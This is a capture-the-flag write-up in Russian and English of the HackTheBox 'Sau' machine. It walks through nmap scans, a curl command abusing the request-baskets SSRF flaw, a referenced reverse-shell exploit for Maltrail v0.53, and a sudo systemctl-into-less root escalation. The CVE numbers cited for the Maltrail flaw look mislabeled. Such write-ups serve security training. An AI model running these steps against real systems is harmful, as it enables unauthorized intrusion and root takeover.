@@ -1,0 +1,81 @@
+HackTheBox Intro To Red Team [Sau] / [RU]
+Начало получение Flag началось со стандартной проверки открытых портов на целевой машине автоматизированным инструментом nmap:
+nmap -sT --min-rate=5000 -T5 -v -p- 10.129.163.212
+Not shown: 61235 closed tcp ports (conn-refused), 4298 filtered tcp ports (no-response)
+PORT      STATE SERVICE
+22/tcp    open  ssh
+55555/tcp open  unknown
+В результате сканирования было обнаружено: 22/tcp порт SecureShell (ssh) и неизвестный открытый порт 55555 транспортного протокола TCP.
+После, я провел детальный анализ версий, OС и применение базового набора скриптов к указанным портам
+nmap -O -sC -sV -p 22,55555 -v --min-rate=5000 -T5 10.129.163.212
+В выводе сканирования был отпечаток открытого ключа ssh и версия сервиса, что в рамках CTF толком не представляет интереса, особенно, когда речь заходит об Easy машинах и 55555/tcp open  http    Golang net/http server
+Целевая ОС - Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+	Задача целевого веб-сервиса – создание и настройка директорий по целевому IP адресу в веб-сервисе, работающая на основе request-baskets v1.2.1
+	Открытые источники по указанной выше библиотеке отсылают к уязвимости CVE-2023-27163, уязвимости SSRF, суть которой заключается в том, что на заранее созданном нами endpoint можно пересылать входящие запросы на внешний URL, но этот URL никак не валидируется, следовательно, указать можно все, что душе угодно - http://169.254.169.254/latest/meta-data/, localhost:8080/admin, file://, 127.0.0.1.
+	Эксплуатация без использования эксплойта была следующей:
+Пункт а) через API создания basket создать корзину с заданной нами json параметрами curl -X POST "http://10.129.163.212:55555/api/baskets/test" \  
+  -H "Content-Type: application/json" \
+  -d '{
+    "forward_url": "http://127.0.0.1:80",
+    "proxy_response": true, 
+    "insecure_tls": false,
+    "expand_path": true,
+    "capacity": 250
+  }' \
+  -v
+	В параметрах был указан и сам внешний URL и включен параметр proxy response, чтобы целевая машина САМА делала запрос к внешнему URL.
+	Пункт б) подключится к корзине http://10.129.163.212:55555/something
+	Путем вышеуказанных манипуляций мне вывело веб страницу серввиса Maltrail v 0.53, в которой также была обнаружена уязвимость RCE - CVE-2023-29357 / CVE-2023-30354.
+	https://github.com/Rubioo02/Maltrail-v0.53-RCE содержит скрипт для эксплуатации вышеуказанной уязвимости, отправляя curl запрос по целевому адресу и содержа в теле данных (-d) параметре username= полезную нагрузку (reverse shell)
+	Попав в систему в домашней директории пользователя был обнаружен первый флаг – user.txt
+	Путем проверки всех способов повышения привелегий внутри системы команла sudo -l вывела, что пользователь может от имени root выполнять команду systemctl status trail.service, также выяснено, что версия systemd – 245, что указывает на наличие уязвимости CVE-2023–26604, работающей по принципу, что пользователю от имени root разрешено выполнение команды systemctl status <name>, большой текст вывода передается при этом  не в cat, в утилиту less, которая позволяет также выполнять иные команды внутри «прокрутки» этого текста.
+	После повышения привелегий через sudo /usr/bin/systemctl status trail.service => !sh в корневой директории был обнаружен root flag
+	
+
+HackTheBox Intro To Red Team [Sau] / [EN]
+
+The process of obtaining the flag started with a standard automated port scan on the target machine using nmap:
+nmap -sT --min-rate=5000 -T5 -v -p- 10.129.163.212
+Not shown: 61235 closed tcp ports (conn-refused), 4298 filtered tcp ports (no-response)
+PORT      STATE SERVICE
+22/tcp    open  ssh
+55555/tcp open  unknown
+The scan revealed two open ports: 22/tcp (SSH) and an unknown TCP port 55555.
+Next, I performed a detailed scan for versions, OS detection, and the default script set:
+nmap -O -sC -sV -p 22,55555 -v --min-rate=5000 -T5 10.129.163.212
+The output included the SSH host key fingerprint and service version, which are generally not very useful for an Easy CTF machine. The interesting part was:
+55555/tcp open  http    Golang net/http server
+The target OS: Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0).
+The purpose of the web service running on the target is to create and configure directories via the target IP address. The service is built on request-baskets v1.2.1.
+Public information about this library points to a vulnerability: CVE-2023-27163, an SSRF issue. The idea is that you can configure a basket endpoint to forward incoming requests to any external URL. This URL is not validated at all, meaning you can supply, for example:
+http://169.254.169.254/latest/meta-data/
+localhost:8080/admin
+file://
+127.0.0.1
+and so on.
+I exploited it manually without a dedicated exploit script:
+Step A: Create a basket via the API with custom JSON parameters:
+curl -X POST "http://10.129.163.212:55555/api/baskets/test" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "forward_url": "http://127.0.0.1:80",
+    "proxy_response": true,
+    "insecure_tls": false,
+    "expand_path": true,
+    "capacity": 250
+  }' -v
+I set the internal URL and enabled proxy_response so that the target machine itself would perform the request.
+Step B: Access the basket:
+http://10.129.163.212:55555/something
+As a result, I received the internal web page of Maltrail v0.53, which is also known to contain an RCE vulnerability: CVE-2023-29357 / CVE-2023-30354.
+The exploit script available at:
+https://github.com/Rubioo02/Maltrail-v0.53-RCE
+sends a crafted curl request with a payload in the POST body (username=) that triggers a reverse shell.
+After gaining access to the system, I found the first flag (user.txt) in the user’s home directory.
+While checking privilege escalation possibilities, I ran:
+sudo -l
+It showed that the user is allowed to run systemctl status trail.service as root. The installed systemd version was 245, which is vulnerable to CVE-2023-26604. This issue arises from the fact that the large output of systemctl status <name> is piped into less, which allows command execution from within the pager.
+After escalation:
+sudo /usr/bin/systemctl status trail.service
+!sh
+I obtained a root shell and found the final flag in /root.
